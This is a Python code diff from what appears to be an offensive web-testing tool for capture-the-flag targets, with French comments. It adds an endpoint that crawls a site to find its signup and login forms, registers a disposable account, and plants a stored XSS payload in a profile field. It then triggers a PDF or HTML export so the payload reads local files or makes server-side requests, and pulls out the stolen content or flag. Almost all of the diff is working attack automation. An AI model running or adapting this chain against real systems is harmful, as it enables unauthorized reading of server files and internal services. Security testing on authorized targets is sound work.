@@ -962,35 +962,10 @@ class XssChainBody(BaseModel):
     via_caido: bool = False
 
 
-@router.post("/xss-chain-read")
-async def xss_chain_read(body: XssChainBody):
-    """Rejoue une suite de requêtes (ex: inscription avec le payload dans un
-    champ de profil, connexion, déclenchement de l'export) en gardant les
-    cookies d'une étape à l'autre, puis analyse la dernière réponse (PDF ou
-    HTML) à la recherche du contenu lu et d'un flag."""
-    if not body.lfi_path and not body.ssrf_url:
-        raise HTTPException(400, "donne lfi_path (lecture d'un fichier local) ou ssrf_url (requête serveur vers une autre cible)")
-    if not body.steps:
-        raise HTTPException(400, "au moins une étape -- ex: inscription avec {XSS_PAYLOAD} dans un champ, puis génération du document")
-    payload = _build_xss_chain_payload(body.lfi_path, body.ssrf_url)
-    # le payload contient &, =, quotes, retours à la ligne -- il doit être
-    # encodé en query-string avant d'atterrir dans une URL ou un corps
-    # x-www-form-urlencoded, sinon il casse les autres champs de la requête
-    # (vérifié : sans ça, "firstname=<script>...&..." tronque le champ au
-    # premier "&" du payload et le script n'est jamais stocké en entier).
-    payload_encoded = urllib.parse.quote_plus(payload)
-
-    results = []
-    last_resp = None
-    async with web_tools.make_client(body.via_caido) as client:
-        for step in body.steps:
-            url = step.url.replace("{XSS_PAYLOAD}", payload_encoded)
-            data = step.data.replace("{XSS_PAYLOAD}", payload_encoded) if step.data else None
-            resp, elapsed, err = await web_tools.send_request(client, url, step.method, data, None, None)
-            results.append({"url": url[:200], "status": resp.status_code if resp else None, "error": err})
-            if resp is not None:
-                last_resp = resp
-
+def _finalize_chain_result(last_resp: httpx.Response | None, payload: str, results: list[dict]) -> dict:
+    """Commun à la chaîne manuelle et à la découverte automatique : convertit
+    la dernière réponse (PDF ou HTML) en texte et cherche le contenu lu / un
+    flag dedans."""
     if last_resp is None:
         raise HTTPException(400, "aucune réponse reçue -- vérifie les URLs des étapes")
 
@@ -1039,3 +1014,193 @@ async def xss_chain_read(body: XssChainBody):
         "file_content": xhr_match.group(3) if xhr_match else None,
         "extracted_text": extracted[:5000],
     }
+
+
+@router.post("/xss-chain-read")
+async def xss_chain_read(body: XssChainBody):
+    """Rejoue une suite de requêtes (ex: inscription avec le payload dans un
+    champ de profil, connexion, déclenchement de l'export) en gardant les
+    cookies d'une étape à l'autre, puis analyse la dernière réponse (PDF ou
+    HTML) à la recherche du contenu lu et d'un flag."""
+    if not body.lfi_path and not body.ssrf_url:
+        raise HTTPException(400, "donne lfi_path (lecture d'un fichier local) ou ssrf_url (requête serveur vers une autre cible)")
+    if not body.steps:
+        raise HTTPException(400, "au moins une étape -- ex: inscription avec {XSS_PAYLOAD} dans un champ, puis génération du document")
+    payload = _build_xss_chain_payload(body.lfi_path, body.ssrf_url)
+    # le payload contient &, =, quotes, retours à la ligne -- il doit être
+    # encodé en query-string avant d'atterrir dans une URL ou un corps
+    # x-www-form-urlencoded, sinon il casse les autres champs de la requête
+    # (vérifié : sans ça, "firstname=<script>...&..." tronque le champ au
+    # premier "&" du payload et le script n'est jamais stocké en entier).
+    payload_encoded = urllib.parse.quote_plus(payload)
+
+    results = []
+    last_resp = None
+    async with web_tools.make_client(body.via_caido) as client:
+        for step in body.steps:
+            url = step.url.replace("{XSS_PAYLOAD}", payload_encoded)
+            data = step.data.replace("{XSS_PAYLOAD}", payload_encoded) if step.data else None
+            resp, elapsed, err = await web_tools.send_request(client, url, step.method, data, None, None)
+            results.append({"url": url[:200], "status": resp.status_code if resp else None, "error": err})
+            if resp is not None:
+                last_resp = resp
+
+    return _finalize_chain_result(last_resp, payload, results)
+
+
+_PASSWORD_FIELD_RE = re.compile(r"pass|mdp|pwd", re.I)
+_LOGINLIKE_FIELD_RE = re.compile(r"login|user|email|courriel|pseudo|identifiant|username", re.I)
+_AUTH_GUESS_PATHS = [
+    "/signup.php", "/register.php", "/inscription.php", "/signup", "/register",
+    "/account/register", "/join", "/create-account", "/login.php", "/connexion.php",
+    "/signin.php", "/login", "/signin", "/account/login", "/auth/login",
+]
+
+
+async def _fetch_forms(client: httpx.AsyncClient, url: str) -> list[dict]:
+    """GET une page, parse ses <form>, et résout leur action en URL absolue
+    -- sans ça une action relative ("index.php", "") finit par pointer sur
+    la mauvaise page une fois rejouée hors contexte."""
+    resp, _, _ = await web_tools.send_request(client, url, "GET", None, None, None)
+    if resp is None:
+        return []
+    parser = _FormParser()
+    parser.feed(resp.text)
+    return [
+        {"action": urllib.parse.urljoin(url, f["action"] or url), "method": f["method"],
+         "inputs": f["inputs"], "page_url": url}
+        for f in parser.forms
+    ]
+
+
+def _build_form_data(form: dict, overrides: dict[str, str]) -> str:
+    """overrides : valeurs déjà encodées (quote_plus) à poser telles
+    quelles -- le payload XSS doit garder EXACTEMENT son encodage, pas être
+    ré-encodé par dessus."""
+    parts = []
+    for i in form["inputs"]:
+        name = i["name"]
+        if name in overrides:
+            parts.append(f"{urllib.parse.quote_plus(name)}={overrides[name]}")
+        elif (i.get("type") or "text").lower() not in _SKIP_INPUT_TYPES:
+            parts.append(f"{urllib.parse.quote_plus(name)}={urllib.parse.quote_plus(i.get('value') or 'test')}")
+    return "&".join(parts)
+
+
+class XssChainAutoBody(BaseModel):
+    url: str  # page où le champ stocké doit ressortir (ex: generate.php, export, profil)
+    lfi_path: str | None = None
+    ssrf_url: str | None = None
+    via_caido: bool = False
+
+
+@router.post("/xss-chain-auto")
+async def xss_chain_auto(body: XssChainAutoBody):
+    """Comme xss-chain-read, mais sans écrire les étapes à la main : crawle
+    le site pour trouver tout seul le formulaire d'inscription (le plus
+    riche en champs avec un mot de passe), celui de connexion, remplit un
+    compte jetable, place le payload dans le premier champ "profil" trouvé
+    (ni login ni mot de passe), puis déclenche le formulaire de la page
+    `url` donnée (ou la recharge en GET si elle n'a pas de formulaire)."""
+    if not body.lfi_path and not body.ssrf_url:
+        raise HTTPException(400, "donne lfi_path ou ssrf_url")
+
+    async with web_tools.make_client(body.via_caido) as client:
+        sink_forms = await _fetch_forms(client, body.url)
+        sink_form = sink_forms[0] if sink_forms else None
+
+        resp0, _, _ = await web_tools.send_request(client, body.url, "GET", None, None, None)
+        origin = urllib.parse.urlparse(body.url)
+        root = f"{origin.scheme}://{origin.netloc}"
+        candidate_urls = []
+        if resp0 is not None:
+            candidate_urls += _same_origin_links(resp0.text, body.url)
+        candidate_urls += [root + p for p in _AUTH_GUESS_PATHS]
+
+        all_forms = list(sink_forms)
+        checked = {body.url}
+        for cu in candidate_urls:
+            if cu in checked:
+                continue
+            checked.add(cu)
+            all_forms += await _fetch_forms(client, cu)
+            auth_like = [f for f in all_forms if any(_PASSWORD_FIELD_RE.search(i["name"]) for i in f["inputs"])]
+            if len({f["page_url"] for f in auth_like}) >= 2:
+                break  # inscription ET connexion trouvées sur 2 pages distinctes -- inutile de continuer
+
+        auth_forms = [f for f in all_forms if any(_PASSWORD_FIELD_RE.search(i["name"]) for i in f["inputs"])]
+        distinct_pages = {f["page_url"] for f in auth_forms}
+        if len(distinct_pages) < 2:
+            raise HTTPException(
+                400,
+                "pas trouvé 2 formulaires distincts avec un champ mot de passe (inscription + connexion) en "
+                "crawlant la page et les chemins courants -- ce site ne suit peut-être pas ce schéma classique, "
+                "utilise la chaîne manuelle ci-dessus (tu peux copier les URLs/champs vus dans Analyser la page).",
+            )
+        auth_forms.sort(key=lambda f: len(f["inputs"]), reverse=True)
+        signup_form = auth_forms[0]
+        login_form = next(f for f in auth_forms if f["page_url"] != signup_form["page_url"])
+
+        profile_field = next(
+            (i["name"] for i in signup_form["inputs"]
+             if (i.get("type") or "text").lower() not in _SKIP_INPUT_TYPES
+             and not _PASSWORD_FIELD_RE.search(i["name"]) and not _LOGINLIKE_FIELD_RE.search(i["name"])),
+            None,
+        )
+        if profile_field is None:
+            raise HTTPException(
+                400,
+                f"formulaire d'inscription trouvé ({signup_form['action']}) mais aucun champ \"profil\" "
+                "(autre que login/mot de passe) pour y placer le payload -- utilise la chaîne manuelle.",
+            )
+
+        payload = _build_xss_chain_payload(body.lfi_path, body.ssrf_url)
+        payload_encoded = urllib.parse.quote_plus(payload)
+        login_val = "bot" + secrets.token_hex(4)
+        pass_val = "Aa1!" + secrets.token_hex(4)
+
+        def _login_pass_overrides(form: dict) -> dict[str, str]:
+            o: dict[str, str] = {}
+            login_f = next((i["name"] for i in form["inputs"]
+                             if _LOGINLIKE_FIELD_RE.search(i["name"]) and not _PASSWORD_FIELD_RE.search(i["name"])), None)
+            pass_f = next((i["name"] for i in form["inputs"] if _PASSWORD_FIELD_RE.search(i["name"])), None)
+            if login_f:
+                o[login_f] = urllib.parse.quote_plus(login_val)
+            if pass_f:
+                o[pass_f] = urllib.parse.quote_plus(pass_val)
+            return o
+
+        signup_overrides = _login_pass_overrides(signup_form)
+        signup_overrides[profile_field] = payload_encoded
+        login_overrides = _login_pass_overrides(login_form)
+
+        results = []
+
+        async def _submit(form: dict, data_qs: str):
+            if form["method"] == "GET":
+                sep = "&" if "?" in form["action"] else "?"
+                full_url = form["action"] + sep + data_qs
+                resp, _, err = await web_tools.send_request(client, full_url, "GET", None, None, None)
+                results.append({"url": full_url[:200], "status": resp.status_code if resp else None, "error": err})
+            else:
+                resp, _, err = await web_tools.send_request(client, form["action"], "POST", data_qs, None, None)
+                results.append({"url": form["action"][:200], "status": resp.status_code if resp else None, "error": err})
+            return resp
+
+        await _submit(signup_form, _build_form_data(signup_form, signup_overrides))
+        await _submit(login_form, _build_form_data(login_form, login_overrides))
+        if sink_form is not None:
+            last_resp = await _submit(sink_form, _build_form_data(sink_form, {}))
+        else:
+            last_resp, _, err = await web_tools.send_request(client, body.url, "GET", None, None, None)
+            results.append({"url": body.url[:200], "status": last_resp.status_code if last_resp else None, "error": err})
+
+    out = _finalize_chain_result(last_resp, payload, results)
+    out["discovery"] = {
+        "signup_form": {"action": signup_form["action"], "method": signup_form["method"], "profile_field_used": profile_field},
+        "login_form": {"action": login_form["action"], "method": login_form["method"]},
+        "sink_form": ({"action": sink_form["action"], "method": sink_form["method"]} if sink_form
+                       else {"note": "pas de formulaire sur cette page -- relue en GET après connexion"}),
+        "generated_login": login_val,
+    }
+    return out
